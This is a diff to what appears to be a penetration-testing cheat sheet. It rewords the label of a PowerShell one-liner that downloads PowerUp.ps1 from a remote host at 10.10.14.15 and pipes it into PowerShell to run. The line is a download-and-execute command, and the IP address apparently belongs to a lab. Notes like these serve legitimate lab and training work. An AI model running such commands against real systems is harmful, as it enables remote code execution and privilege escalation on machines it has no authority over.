@@ -1,7 +1,7 @@
 __Windows MISC__
 ```ps
 Windows powershell version of wget ex >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
-Can also run this to execute program upon upload >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1') | powershell -noprofile -
+Full command to download and run file >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1') | powershell -noprofile -
 ```
 __CMS Info__
 ```sh
